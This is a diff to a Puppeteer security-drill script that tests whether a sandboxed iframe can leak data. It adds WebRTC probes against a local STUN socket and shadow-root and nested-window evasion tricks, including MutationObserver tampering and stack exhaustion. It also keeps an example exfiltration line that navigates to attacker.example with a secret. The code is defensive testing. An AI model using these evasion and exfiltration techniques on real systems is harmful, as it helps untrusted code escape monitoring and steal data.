@@ -22,6 +22,9 @@
 //   blocked  — the module CDN OUTSIDE its two allowlisted paths (path scoping)
 //   allowed  — the bundler's own module origins, the frame's own origin, and the
 //              SDK MessagePort (not CSP-governed — the control assertion)
+//   absent   — WebRTC, which no directive governs: a local UDP socket must receive nothing
+//              from the frame, nor from a nested document in an unattended run. The control is
+//              a nested document in an attended frame, which still sends.
 //   OBSERVED, NOT BLOCKED — frame self-navigation to an EXTERNAL origin. That is
 //              the booked browser-parity residual (finding C1); the drill fails
 //              if it ever starts claiming otherwise.
@@ -152,7 +155,207 @@ const NAV = `location.href = 'https://attacker.example/?d=secret';`;
 // — by `appRouteHardened`.
 const SELF_NAV = `location.href = '/__drill_landing.html';`;
 
-const docs = { main: MAIN, form: FORM, nav: NAV, selfnav: SELF_NAV };
+// Each asks a STUN server on this machine for its address. One packet there is one that a job
+// could have sent anywhere.
+const stun = (await import('node:dgram')).createSocket('udp4');
+let stunPackets = 0;
+stun.on('message', () => stunPackets++);
+await new Promise((r) => stun.bind(0, '127.0.0.1', r));
+const RTC = `
+  const peer = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:${stun.address().port}' }] });
+  peer.createDataChannel('x');
+  peer.createOffer().then((offer) => peer.setLocalDescription(offer));
+`;
+const nestedRtc = JSON.stringify(`<script>${RTC}</script>`).replace(/<\//g, '<\\/');
+const RTC_PROBE = `await record('rtc', () => { ${RTC} });`;
+const NESTED_RTC = `
+  const host = document.createElement('div');
+  document.body.append(host);
+  for (const parent of [document.body, host.attachShadow({ mode: 'closed' })]) {
+    const f = document.createElement('iframe');
+    f.srcdoc = ${nestedRtc};
+    parent.append(f);
+  }
+  const js = document.createElement('iframe');
+  js.src = 'javascript:' + encodeURIComponent(${JSON.stringify(RTC)});
+  document.body.append(js);
+`;
+
+/** What a job can do so that a shadow tree attached afterwards is not watched. */
+const TAMPER = {
+  observer: 'window.MutationObserver = class { observe() {} };',
+  options: 'Object.prototype.attributes = false; Object.prototype.attributeOldValue = true;',
+  // Attach with little stack left, so that a call after the native one overflows.
+  stack: 'deep = true;',
+};
+const shadowRtc = (tamper) => `
+  let deep = false;
+  ${tamper}
+  const attach = (el) => {
+    if (!deep) return el.attachShadow({ mode: 'open' });
+    const down = () => { try { down(); } catch {} if (!el.shadowRoot) { try { el.attachShadow({ mode: 'open' }); } catch {} } };
+    down();
+    return el.shadowRoot;
+  };
+  for (let i = 0; i < 20; i++) {
+    const host = document.createElement('div');
+    document.body.append(host);
+    try { attach(host); } catch {}
+    // A root whose watch failed is still there to use.
+    const root = host.shadowRoot;
+    if (!root) continue;
+    const f = document.createElement('iframe');
+    f.srcdoc = ${nestedRtc};
+    root.append(f);
+  }
+`;
+/** Append a frame that uses WebRTC to a shadow root which `attachShadow` did not make. */
+const TEMPLATE = `<template shadowrootmode="open"><b>x</b></template>`;
+const markupRtc = (makeRoot) => `
+  const host = document.body.appendChild(document.createElement('div'));
+  let root;
+  try { ${makeRoot} } catch {}
+  if (root) {
+    const f = document.createElement('iframe');
+    f.srcdoc = ${nestedRtc};
+    root.append(f);
+  }
+`;
+const markupDocs = {
+  markupsethtml: markupRtc(`
+    host.setHTML('<div>${TEMPLATE}</div>', { sanitizer: {} });
+    root = host.firstChild.shadowRoot;`),
+  markupparsehtml: markupRtc(`
+    const made = Document.parseHTML('<div>${TEMPLATE}</div>', { sanitizer: {} }).body.firstChild;
+    host.append(made);
+    root = made.shadowRoot;`),
+  markuptextnode: markupRtc(`
+    const text = host.appendChild(document.createTextNode('t'));
+    text.afterHTMLUnsafe('<div>${TEMPLATE}</div>');
+    root = text.nextSibling.shadowRoot;`),
+};
+/**
+ * Try every way to get a shadow root without `attachShadow`, and record those that gave one.
+ * The methods are found by looking, with a wider pattern than the script of m3.html uses.
+ */
+const ROOTS = `
+  const markup = '<div>${TEMPLATE.replace('">', '" shadowrootclonable="">')}</div>';
+  const hasRoot = (node) => !!node && [node, ...node.querySelectorAll('*')].some((n) => n.shadowRoot);
+  const box = () => document.body.appendChild(document.createElement('div'));
+  const options = { sanitizer: {}, includeShadowRoots: true };
+  const roots = [];
+  const attempt = async (name, make) => {
+    try { if (hasRoot(await make())) roots.push(name); } catch {}
+  };
+  const written = async (result) => {
+    if (!(result instanceof WritableStream)) return;
+    const writer = result.getWriter();
+    await writer.write(markup);
+    await writer.close();
+  };
+  const subjects = {
+    Element: () => { const outer = box(); return [outer, outer.appendChild(document.createElement('p'))]; },
+    ShadowRoot: () => { const inner = box().attachShadow({ mode: 'open' }); return [inner, inner]; },
+    CharacterData: () => { const outer = box(); return [outer, outer.appendChild(document.createTextNode('t'))]; },
+  };
+  for (const type of Object.getOwnPropertyNames(window)) {
+    const { value } = Object.getOwnPropertyDescriptor(window, type);
+    if (typeof value !== 'function') continue;
+    for (const name of Object.getOwnPropertyNames(value)) {
+      if (/HTML/.test(name) && typeof value[name] === 'function') {
+        await attempt(type + '.' + name, () => value[name](markup, options));
+      }
+    }
+    for (const name of subjects[type] ? Object.getOwnPropertyNames(value.prototype) : []) {
+      if (!/HTML/.test(name)) continue;
+      await attempt(type + '#' + name, async () => {
+        const [outer, subject] = subjects[type]();
+        if (typeof subject[name] !== 'function') subject[name] = markup;
+        else if (name === 'insertAdjacentHTML') subject[name]('beforeend', markup, options);
+        else await written(subject[name](markup, options));
+        return outer;
+      });
+    }
+  }
+  const inert = () => document.implementation.createHTMLDocument('');
+  const others = {
+    'DOMParser html': () => new DOMParser().parseFromString(markup, 'text/html', options),
+    'DOMParser xhtml': () =>
+      new DOMParser().parseFromString('<html xmlns="http://www.w3.org/1999/xhtml">' + markup + '</html>', 'application/xhtml+xml'),
+    'Range': () => document.createRange().createContextualFragment(markup),
+    'template content': () => {
+      const t = document.createElement('template');
+      t.innerHTML = markup;
+      return document.importNode(t.content, true);
+    },
+    'importNode': () => { const d = inert(); d.body.innerHTML = markup; return document.importNode(d.body, true); },
+    'adoptNode': () => { const d = inert(); d.body.innerHTML = markup; return box().appendChild(document.adoptNode(d.body.firstChild)); },
+    'document.write': () => { const d = inert(); d.open(); d.write(markup); d.close(); return d; },
+    'cloneNode': () => {
+      const host = document.createElement('div');
+      host.attachShadow({ mode: 'open', clonable: true });
+      return host.cloneNode(true);
+    },
+    'execCommand': () => {
+      const e = box();
+      e.contentEditable = 'true';
+      e.focus();
+      document.execCommand('insertHTML', false, markup);
+      return e;
+    },
+  };
+  for (const [name, make] of Object.entries(others)) await attempt(name, make);
+  await record('roots', () => roots);
+  // A root made by attachShadow, reached in the two ways that do not name it.
+  customElements.define('x-inside', class extends HTMLElement {
+    constructor() {
+      super();
+      const internals = this.attachInternals();
+      this.attachShadow({ mode: 'closed' });
+      const f = document.createElement('iframe');
+      f.srcdoc = ${nestedRtc};
+      internals.shadowRoot.append(f);
+    }
+  });
+  box().innerHTML = '<x-inside></x-inside>';
+`;
+/** Reopen the document, which removes its nodes, and use a frame in the new body. */
+const REOPEN = `
+  document.open();
+  document.close();
+  if (!document.documentElement) document.append(document.createElement('html'));
+  if (!document.body) document.documentElement.append(document.createElement('body'));
+  const f = document.createElement('iframe');
+  f.srcdoc = ${nestedRtc};
+  document.body.append(f);
+`;
+/** An `<object>` and an `<embed>` make a nested window each, though neither is a frame. */
+const OBJECTS = `
+  for (const [tag, attr] of [['object', 'data'], ['embed', 'src']]) {
+    const el = document.createElement(tag);
+    el.setAttribute(attr, 'about:blank');
+    document.body.append(el);
+  }
+  await new Promise((r) => setTimeout(r, 200));
+  await record('windows', () => window.length);
+`;
+const shadowDocs = {
+  ...Object.fromEntries(Object.entries(TAMPER).map(([name, t]) => [`shadow${name}`, shadowRtc(t)])),
+  ...markupDocs,
+  roots: ROOTS,
+  reopen: REOPEN,
+};
+
+const docs = {
+  ...shadowDocs,
+  objects: OBJECTS,
+  main: MAIN,
+  form: FORM,
+  nav: NAV,
+  selfnav: SELF_NAV,
+  rtc: RTC_PROBE,
+  nestedrtc: NESTED_RTC,
+};
 for (const [name, body] of Object.entries(docs)) fs.writeFileSync(join(DIST, `__drill_${name}.html`), probeDoc(body));
 
 /**
@@ -195,11 +398,11 @@ const landingDoc = m3
 
 fs.writeFileSync(join(DIST, '__drill_landing.html'), landingDoc);
 
-const parentHtml = (doc, flags, withPort) => `<!doctype html><meta charset=utf-8><body><script>
+const parentHtml = (doc, flags, withPort, query) => `<!doctype html><meta charset=utf-8><body><script>
 const f = document.createElement('iframe');
 f.setAttribute('sandbox', ${JSON.stringify(`${M3_SANDBOX_FLAGS} ${flags}`.trim())});
 f.setAttribute('allow', '');
-f.src = '/__drill_${doc}.html';
+f.src = '/__drill_${doc}.html?${query}';
 f.onload = () => {
   window.__loads = (window.__loads || 0) + 1;
   ${
@@ -241,6 +444,7 @@ const makeServer = ({ csp, spaDestination }) =>
           url.searchParams.get('doc'),
           url.searchParams.get('flags') || '',
           url.searchParams.get('port') === '1',
+          url.searchParams.get('query') || '',
         ),
       );
     }
@@ -290,7 +494,7 @@ const browser = await puppeteer.launch({
   headless: 'new',
   args: ['--no-sandbox', '--disable-dev-shm-usage'],
 });
-const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) => {
+const run = async (doc, { flags = '', port = false, wait, origin = PORT, query = '' } = {}) => {
   const page = await browser.newPage();
   const requests = [];
   await page.setRequestInterception(true);
@@ -298,7 +502,7 @@ const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) 
     requests.push(r.url());
     r.url().includes('attacker.example') ? r.abort() : r.continue();
   });
-  await page.goto(`http://127.0.0.1:${origin}/parent?doc=${doc}&flags=${flags}&port=${port ? 1 : 0}`, {
+  await page.goto(`http://127.0.0.1:${origin}/parent?doc=${doc}&flags=${flags}&port=${port ? 1 : 0}&query=${query}`, {
     waitUntil: 'load',
   });
   try {
@@ -323,6 +527,31 @@ const nav = await run('nav', { wait: 'window.__loads > 1 || window.__probe !== u
 const selfNavHardened = await run('selfnav', { wait: 'window.__probe !== undefined' });
 const selfNavBaseline = await run('selfnav', { wait: 'window.__probe !== undefined', origin: BASELINE_PORT });
 
+/** How many packets the STUN socket receives while `doc` runs. */
+const packetsFrom = async (doc, query) => {
+  const before = stunPackets;
+  await run(doc, { query, wait: 'window.__probe !== undefined' });
+  return stunPackets - before;
+};
+const rtcPackets = await packetsFrom('rtc', '');
+const nestedRtcPackets = await packetsFrom('nestedrtc', 'unattended');
+// The control: an attended frame keeps its nested documents, and they have constructors.
+const attendedNestedRtcPackets = await packetsFrom('nestedrtc', '');
+const attackPackets = {};
+for (const name of Object.keys(shadowDocs)) {
+  attackPackets[name] = { run: await packetsFrom(name, 'unattended'), control: await packetsFrom(name, '') };
+}
+
+const rootsMade = async (query) =>
+  (await run('roots', { query, wait: 'window.__probe !== undefined' })).probe?.results.roots?.value;
+const unattendedRoots = await rootsMade('unattended');
+const attendedRoots = await rootsMade('');
+
+const objectWindows = async (query) =>
+  (await run('objects', { query, wait: 'window.__probe !== undefined' })).probe?.results.windows?.value;
+const unattendedObjectWindows = await objectWindows('unattended');
+const attendedObjectWindows = await objectWindows('');
+
 /** What each origin answers for a path — the rewrite behaviour, R3-353/R3-354. */
 const fetchPath = async (origin, pathname) => {
   const page = await browser.newPage();
@@ -345,6 +574,7 @@ const baselineDocOnHardened = await fetchPath(PORT, '/index.html');
 const baselineDocOnBaseline = await fetchPath(BASELINE_PORT, '/index.html');
 
 await browser.close();
+stun.close();
 server.close();
 baselineServer.close();
 for (const name of Object.keys(docs)) fs.rmSync(join(DIST, `__drill_${name}.html`), { force: true });
@@ -369,6 +599,22 @@ const checks = [
     violated(form, 'form-action', 'attacker.example/f'),
   ],
   ['no attacker request escaped the frame', main.attackerRequests.length === 0 && form.attackerRequests.length === 0],
+  ['WebRTC sends nothing from the frame', rtcPackets === 0],
+  ['WebRTC sends nothing from a nested document in an unattended run', nestedRtcPackets === 0],
+  ['NEGATIVE CONTROL: a nested document in an attended frame does send', attendedNestedRtcPackets > 0],
+  ...Object.entries(attackPackets).flatMap(([name, { run, control }]) => [
+    [`WebRTC sends nothing from an unattended run through ${name}`, run === 0],
+    [`NEGATIVE CONTROL: ${name} in an attended frame does send`, control > 0],
+  ]),
+  [`an unattended run gets a shadow root only from attachShadow (${unattendedRoots})`, unattendedRoots?.length === 0],
+  [
+    `NEGATIVE CONTROL: an attended frame gets one in ${attendedRoots?.length} other ways`,
+    ['Element#setHTML', 'Document.parseHTML', 'CharacterData#afterHTMLUnsafe', 'cloneNode'].every((name) =>
+      attendedRoots?.includes(name),
+    ),
+  ],
+  ['an <object> and an <embed> leave no nested window in an unattended run', unattendedObjectWindows === 0],
+  ['NEGATIVE CONTROL: in an attended frame each makes one', attendedObjectWindows === 2],
   // Controls — an M3 app must still BOOT AND RUN.
   ["the frame's own origin stays fetchable ('self' resolves in an opaque origin)", results.fetchSelf?.value === 200],
   ['dependency resolution (/dep_tree/) is allowed', results.fetchDepTree?.ok === true],
